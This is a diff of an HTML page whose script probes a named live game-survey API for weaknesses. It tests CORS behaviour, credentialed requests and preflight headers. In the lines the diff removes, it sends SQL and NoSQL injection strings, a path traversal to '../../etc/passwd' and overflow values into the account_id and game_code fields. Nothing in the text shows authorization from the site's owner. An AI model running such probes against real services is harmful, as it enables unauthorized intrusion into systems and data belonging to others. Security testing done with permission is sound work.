@@ -4,28 +4,15 @@
 <script>
 const out=document.getElementById('out'); const R=[];
 const API='https://cpm-surveyform.vps.com.vn/api/v1/';
-function rec(n,v){R.push(n+' = '+v);}
-async function t(name,fn){try{rec(name,await fn());}catch(e){rec(name,'ERR '+e);}}
+const B='{"game_id":"webview_minigame_stock","account_id":"1"}';
+function rec(n,v){R.push(n+' = '+v); out.textContent=R.join('\n');}
+function to(ms){const c=new AbortController();setTimeout(()=>c.abort(),ms);return c.signal;}
+async function t(name,fn){try{rec(name,await fn());}catch(e){rec(name,'ERR '+e.name);}}
 (async()=>{
-  // 1. plain CORS GET/POST
-  await t('plain_post', async()=>{const r=await fetch(API+'access_token_stock',{method:'POST',headers:{'Content-Type':'text/plain'},body:'{"game_id":"webview_minigame_stock","account_id":"1"}'});return r.status+'/'+(await r.text()).slice(0,60);});
-  // 2. credentials include (distinguishes ACAO:* from reflected origin)
-  await t('cred_include', async()=>{const r=await fetch(API+'access_token_stock',{method:'POST',credentials:'include',headers:{'Content-Type':'text/plain'},body:'{"game_id":"webview_minigame_stock","account_id":"1"}'});return r.status+'/'+(await r.text()).slice(0,60);});
-  // 3. json content-type (preflight)
-  await t('json_preflight', async()=>{const c=new AbortController();setTimeout(()=>c.abort(),12000);const r=await fetch(API+'access_token_stock',{method:'POST',headers:{'Content-Type':'application/json'},body:'{"game_id":"webview_minigame_stock","account_id":"1"}',signal:c.signal});return r.status+'/'+(await r.text()).slice(0,60);});
-  // 4. custom header (preflight)
-  await t('custom_header', async()=>{const c=new AbortController();setTimeout(()=>c.abort(),12000);const r=await fetch(API+'access_token_stock',{method:'POST',headers:{'Content-Type':'text/plain','X-Probe':'1'},body:'{"game_id":"webview_minigame_stock","account_id":"1"}',signal:c.signal});return r.status;});
-  // 5. OPTIONS preflight raw
-  await t('options', async()=>{const c=new AbortController();setTimeout(()=>c.abort(),12000);const r=await fetch(API+'access_token_stock',{method:'OPTIONS',headers:{'Access-Control-Request-Method':'POST','Access-Control-Request-Headers':'content-type'},signal:c.signal});return r.status+' acao='+r.headers.get('access-control-allow-origin')+' acam='+r.headers.get('access-control-allow-methods')+' acah='+r.headers.get('access-control-allow-headers')+' acac='+r.headers.get('access-control-allow-credentials');});
-  // 6. injection payloads on account_id
-  const inj=['1 OR 1=1','1\' OR \'1\'=\'1','{"$ne":null}','{"$gt":""}','1;--','../../etc/passwd','%00','9223372036854775807','-1','0'];
-  for(const p of inj){
-    await t('inj['+p+']', async()=>{const c=new AbortController();setTimeout(()=>c.abort(),10000);const r=await fetch(API+'access_token_stock',{method:'POST',headers:{'Content-Type':'text/plain'},body:JSON.stringify({game_id:'webview_minigame_stock',account_id:p,tracking_id:'1'}),signal:c.signal});const x=await r.text();return r.status+' '+x.slice(0,90);});
-  }
-  // 7. game_code injection
-  for(const p of ['StockSanCup\' OR \'1\'=\'1','{"$ne":null}','StockSanCup;--']){
-    await t('gc['+p+']', async()=>{const c=new AbortController();setTimeout(()=>c.abort(),10000);const r=await fetch(API+'get_playturn_stock',{method:'POST',headers:{'Content-Type':'text/plain'},body:JSON.stringify({game_id:'webview_minigame_stock',account_id:'1',game_code:p}),signal:c.signal});const x=await r.text();return r.status+' '+x.slice(0,110);});
-  }
-  out.textContent=R.join('\n'); out.className='done'; document.title='DONE';
+  await t('plain_post', async()=>{const r=await fetch(API+'access_token_stock',{method:'POST',headers:{'Content-Type':'text/plain'},body:B,signal:to(8000)});return r.status+' '+(await r.text()).slice(0,70);});
+  await t('cred_include', async()=>{const r=await fetch(API+'access_token_stock',{method:'POST',credentials:'include',headers:{'Content-Type':'text/plain'},body:B,signal:to(8000)});return r.status+' '+(await r.text()).slice(0,70);});
+  await t('options', async()=>{const r=await fetch(API+'access_token_stock',{method:'OPTIONS',headers:{'Access-Control-Request-Method':'POST','Access-Control-Request-Headers':'content-type'},signal:to(8000)});return r.status+' acao='+r.headers.get('access-control-allow-origin')+' acam='+r.headers.get('access-control-allow-methods')+' acah='+r.headers.get('access-control-allow-headers');});
+  await t('json_preflight', async()=>{const r=await fetch(API+'access_token_stock',{method:'POST',headers:{'Content-Type':'application/json'},body:B,signal:to(8000)});return r.status+' '+(await r.text()).slice(0,70);});
+  out.className='done'; document.title='DONE';
 })();
 </script></body></html>
